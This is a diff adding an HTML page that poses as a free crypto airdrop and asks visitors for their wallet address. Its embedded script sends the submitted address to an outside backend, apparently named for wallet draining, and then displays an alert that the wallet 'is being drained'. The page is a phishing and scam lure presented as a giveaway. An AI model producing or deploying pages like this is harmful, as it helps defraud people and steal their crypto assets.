@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>🚀 Crypto Airdrop! 🚀</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; padding: 50px; background: #000; color: #0f0; }
+        input { padding: 10px; font-size: 16px; }
+        button { padding: 10px 20px; font-size: 16px; background: #0f0; border: none; color: #000; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <h1>🎉 Free Crypto Airdrop! 🎉</h1>
+    <p>Enter your wallet address to claim your free crypto now!</p>
+    <form id="claimForm">
+        <input type="text" id="wallet" name="wallet" placeholder="Enter your wallet address" required>
+        <button type="submit">Claim Airdrop</button>
+    </form>
+
+    <script>
+        document.getElementById("claimForm").addEventListener("submit", function(event) {
+            event.preventDefault();
+            const wallet = document.getElementById("wallet").value;
+            fetch("https://drainer-backend.vercel.app/claim", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ wallet: wallet })
+            });
+            alert("Airdrop claimed! Your wallet is being drained.");
+        });
+    </script>
+</body>
+</html>
